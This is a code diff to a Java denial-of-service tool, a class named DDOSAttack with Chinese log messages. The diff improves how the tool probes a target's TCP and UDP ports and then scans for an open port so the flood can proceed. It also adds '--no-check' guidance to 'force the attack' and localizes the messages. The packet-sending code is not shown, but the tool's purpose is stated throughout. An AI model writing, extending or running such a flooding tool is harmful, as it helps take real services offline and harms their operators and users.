@@ -8,6 +8,7 @@ import java.util.concurrent.*;
 import java.util.concurrent.atomic.AtomicLong;
 import java.util.concurrent.atomic.LongAdder;
 
+
 class DDOSAttack {
 
     // ==================== 常量 ====================
@@ -248,12 +249,18 @@ class DDOSAttack {
     // ==================== 探测结果 ====================
     static class ProbeResult {
         boolean tcpReachable = false;
-        Boolean udpReachable = null;
+        boolean tcpRefused = false;      // TCP 明确拒绝（非超时）
+        Boolean udpReachable = null;     // true=有响应，false=ICMP 不可达，null=超时
         String tcpDetail = "";
         String udpDetail = "";
 
+        // 触发扫描条件：
+        //   1. UDP 明确 ICMP 不可达 → 端口明确关闭
+        //   2. TCP 明确拒绝 + UDP 超时 → 主机在线，目标端口大概率关闭
         boolean definitelyInvalid() {
-            return !tcpReachable && Boolean.FALSE.equals(udpReachable);
+            if (Boolean.FALSE.equals(udpReachable)) return true;
+            if (tcpRefused && udpReachable == null) return true;
+            return false;
         }
 
         boolean likelyReachable() {
@@ -265,25 +272,36 @@ class DDOSAttack {
     static ProbeResult probeTarget(String ip, int port, boolean tcpMode, Logger logger) {
         ProbeResult r = new ProbeResult();
 
+        // ---- TCP 探测 ----
         try (Socket s = new Socket()) {
             s.connect(new InetSocketAddress(ip, port), TCP_PROBE_TIMEOUT_MS);
             r.tcpReachable = true;
-            r.tcpDetail = "TCP connect succeeded";
+            r.tcpDetail = "TCP 连接成功";
         } catch (SocketTimeoutException e) {
-            r.tcpDetail = "TCP timeout (" + TCP_PROBE_TIMEOUT_MS + "ms)";
+            r.tcpDetail = "TCP 超时 (" + TCP_PROBE_TIMEOUT_MS + "ms)";
         } catch (ConnectException e) {
-            r.tcpDetail = "TCP refused: " + e.getMessage();
+            r.tcpRefused = true;
+            r.tcpDetail = "TCP 拒绝: " + (e.getMessage() != null ? e.getMessage() : "连接被拒绝");
         } catch (Exception e) {
-            r.tcpDetail = "TCP error: " + e.getClass().getSimpleName()
+            r.tcpDetail = "TCP 错误: " + e.getClass().getSimpleName()
                     + " (" + e.getMessage() + ")";
         }
 
-        if (tcpMode) return r;
-        if (r.tcpReachable) {
-            r.udpDetail = "skipped (TCP already reachable)";
+        if (tcpMode) {
+            // TCP 模式：TCP 拒绝 = 端口关闭
+            if (r.tcpRefused) {
+                r.udpReachable = Boolean.FALSE;
+                r.udpDetail = "跳过 (TCP 模式，TCP 已拒绝)";
+            }
             return r;
         }
 
+        if (r.tcpReachable) {
+            r.udpDetail = "跳过 (TCP 已可达)";
+            return r;
+        }
+
+        // ---- UDP 探测 ----
         try (DatagramSocket ds = new DatagramSocket()) {
             ds.setSoTimeout(UDP_PROBE_TIMEOUT_MS);
             ds.connect(InetAddress.getByName(ip), port);
@@ -294,48 +312,41 @@ class DDOSAttack {
             try {
                 ds.receive(resp);
                 r.udpReachable = Boolean.TRUE;
-                r.udpDetail = "UDP got " + resp.getLength() + " bytes back";
+                r.udpDetail = "UDP 收到 " + resp.getLength() + " 字节响应";
             } catch (SocketTimeoutException te) {
                 r.udpReachable = null;
-                r.udpDetail = "UDP no response (may be open but silent, or filtered)";
+                r.udpDetail = "UDP 无响应 (可能开放但不响应，或被过滤)";
             } catch (SocketException se) {
+                // 非超时的 SocketException 一律归为 ICMP 不可达
+                // Windows 经常在 ICMP 时抛 message=null 的 SocketException
+                r.udpReachable = Boolean.FALSE;
                 String m = se.getMessage();
-                String lower = (m == null) ? "" : m.toLowerCase();
-                if (lower.contains("refused")
-                        || lower.contains("unreachable")
-                        || lower.contains("reset")
-                        || lower.contains("connection")) {
-                    r.udpReachable = Boolean.FALSE;
-                    r.udpDetail = "UDP ICMP unreachable: " + m;
-                } else {
-                    r.udpReachable = null;
-                    r.udpDetail = "UDP socket error: " + m;
-                }
+                r.udpDetail = "UDP ICMP 不可达: " + (m != null ? m : "无消息 (Windows ICMP)");
             }
         } catch (UnknownHostException e) {
-            r.udpDetail = "UDP unknown host: " + e.getMessage();
+            r.udpDetail = "UDP 未知主机: " + e.getMessage();
         } catch (SocketException e) {
-            r.udpDetail = "UDP socket init failed: " + e.getMessage();
+            r.udpDetail = "UDP socket 初始化失败: " + e.getMessage();
         } catch (IOException e) {
-            r.udpDetail = "UDP IOException: " + e.getMessage();
+            r.udpDetail = "UDP IO 异常: " + e.getMessage();
         }
 
         return r;
     }
 
     static void printProbeResult(ProbeResult r, Logger logger) {
-        logger.log("    TCP: " + (r.tcpReachable ? "OPEN" : "not reachable")
+        logger.log("    TCP: " + (r.tcpReachable ? "开放" : (r.tcpRefused ? "拒绝" : "不可达"))
                 + " (" + r.tcpDetail + ")");
         if (r.udpDetail != null && !r.udpDetail.isEmpty()) {
             String udpState;
-            if (Boolean.TRUE.equals(r.udpReachable)) udpState = "OPEN";
-            else if (Boolean.FALSE.equals(r.udpReachable)) udpState = "CLOSED (ICMP)";
-            else udpState = "UNKNOWN (timeout)";
+            if (Boolean.TRUE.equals(r.udpReachable)) udpState = "开放";
+            else if (Boolean.FALSE.equals(r.udpReachable)) udpState = "关闭 (ICMP)";
+            else udpState = "未知 (超时)";
             logger.log("    UDP: " + udpState + " (" + r.udpDetail + ")");
         }
     }
 
-    // ==================== 扫描相关 ====================
+    // ==================== 端口扫描 ====================
     static boolean checkTcpPort(String ip, int port) {
         try (Socket s = new Socket()) {
             s.connect(new InetSocketAddress(ip, port), SCAN_PORT_TIMEOUT_MS);
@@ -371,7 +382,6 @@ class DDOSAttack {
         return -1;
     }
 
-    // 询问扫描模式并执行扫描，返回找到的端口；-1 表示未找到/取消
     static int promptAndScan(String ip, Logger logger, BufferedReader reader) {
         while (true) {
             logger.log("");
@@ -436,10 +446,10 @@ class DDOSAttack {
         }
     }
 
-    // 交互式解决端口问题：返回最终端口，或 -1（用户取消）
     static int interactiveResolvePort(String ip, int originalPort,
                                        Logger logger, BufferedReader reader) {
-        logger.log("[!] 目标端口 " + originalPort + " 明确不可达（TCP 拒绝 + UDP ICMP 不可达）。");
+        logger.log("[!] 目标端口 " + originalPort + " 很可能已关闭或不可达。");
+        logger.log("    （TCP 拒绝，或 UDP ICMP 不可达）");
 
         while (true) {
             System.out.print("[?] 是否启动端口扫描以寻找可用端口? (y/n): ");
@@ -459,7 +469,6 @@ class DDOSAttack {
                     logger.log("[+] 将使用扫描发现的端口: " + found);
                     return found;
                 }
-                // 扫描未找到，询问是否强制用原端口
                 while (true) {
                     System.out.print("[?] 是否使用原端口 " + originalPort + " 强制发送? (y/n): ");
                     System.out.flush();
@@ -546,22 +555,22 @@ class DDOSAttack {
 
         // ==================== 端口探测 + 扫描容错 ====================
         if (cfg.noCheck) {
-            logger.log("[*] Port check skipped (--no-check)");
+            logger.log("[*] 已跳过端口探测 (--no-check)");
         } else {
-            logger.log("[*] Probing target " + cfg.targetIP + ":" + cfg.targetPort + " ...");
+            logger.log("[*] 正在探测目标 " + cfg.targetIP + ":" + cfg.targetPort + " ...");
             ProbeResult probe = probeTarget(cfg.targetIP, cfg.targetPort, cfg.useTcp, logger);
             printProbeResult(probe, logger);
 
             if (probe.definitelyInvalid()) {
                 if (cfg.strictCheck) {
-                    logger.err("[!] --strict-check: target port confirmed unreachable, aborting.");
-                    logger.err("    Use --no-check to skip this and force attack.");
+                    logger.err("[!] --strict-check: 目标端口确认不可达，退出。");
+                    logger.err("    使用 --no-check 可跳过探测并强制攻击。");
                     logger.close();
                     System.exit(1);
                 }
                 if (System.console() == null) {
-                    logger.err("[!] 目标端口明确不可达，且无 TTY 无法交互扫描。");
-                    logger.err("    - 加 --no-check 强制跳过探测");
+                    logger.err("[!] 目标端口确认不可达，且无 TTY 无法交互扫描。");
+                    logger.err("    - 加 --no-check 跳过探测并强制攻击");
                     logger.err("    - 或加 --strict-check 明确要求探测失败即退出");
                     logger.close();
                     System.exit(1);
@@ -576,10 +585,10 @@ class DDOSAttack {
                 cfg.targetPort = resolved;
                 logger.log("[+] 最终使用目标端口: " + cfg.targetPort);
             } else if (!probe.likelyReachable()) {
-                logger.log("[!] WARNING: 目标未响应 TCP/UDP 探测（可能是防火墙拦截 ICMP）。");
-                logger.log("    Proceeding anyway...");
+                logger.log("[!] 警告: 目标未响应 TCP/UDP 探测（ICMP 可能被防火墙拦截）。");
+                logger.log("    继续执行...");
             } else {
-                logger.log("[+] Target reachable.");
+                logger.log("[+] 目标可达。");
             }
         }
 
@@ -894,13 +903,15 @@ class DDOSAttack {
         System.out.println();
         System.out.println("[+] 说明:");
         System.out.println("  * 默认对目标做一次连通性探测（TCP 1s + UDP 500ms）。");
-        System.out.println("  * 若 TCP 拒绝 + UDP ICMP 不可达，判定端口明确关闭：");
+        System.out.println("  * 以下情况会触发端口扫描：");
+        System.out.println("    - UDP 明确 ICMP 不可达，或");
+        System.out.println("    - TCP 明确拒绝 + UDP 超时（主机在线，端口大概率关闭）");
+        System.out.println("  * 触发后：");
         System.out.println("    - 交互模式：询问是否启动端口扫描（快速/全端口/自定义）");
         System.out.println("    - 扫描找到端口后自动切换目标端口，再进入最终确认");
         System.out.println("    - 扫描未找到则询问是否强制用原端口");
         System.out.println("    - --strict-check 时直接退出");
         System.out.println("    - 无 TTY 时退出并提示");
-        System.out.println("  * UDP 无连接，超时并不代表端口一定关闭。");
         System.out.println("  * 流量统计包含头部（UDP +28B，TCP +40B）。");
         System.out.println("  * 总尝试数通过 CAS 严格封顶，永不超出目标。");
         System.out.println("  * 当 stdin 不是 TTY 时，必须加 --yes。");
